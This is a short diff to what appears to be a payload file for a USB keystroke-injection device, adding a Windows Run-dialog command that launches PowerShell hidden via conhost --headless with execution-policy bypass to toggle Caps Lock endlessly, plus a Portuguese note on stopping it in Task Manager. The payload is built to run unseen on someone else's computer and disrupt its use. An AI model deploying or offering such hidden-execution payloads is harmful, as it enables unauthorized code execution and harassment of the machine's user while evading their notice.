@@ -17,3 +17,7 @@ void loop() {}
 ==============
 Win + r powershell ENTER
 Add-Type -AssemblyName System.Windows.Forms; while ($true) { [System.Windows.Forms.SendKeys]::SendWait("{CAPSLOCK}"); Start-Sleep -Milliseconds 50 }
+============
+Win+r
+conhost.exe --headless powershell.exe -NoP -ep Bypass -Command "Add-Type -AssemblyName System.Windows.Forms; while ($true) { [System.Windows.Forms.SendKeys]::SendWait('{CAPSLOCK}'); Start-Sleep -Milliseconds 400 }"
+para desligar va no gerenciador de tarefas e feche Windows Powershell
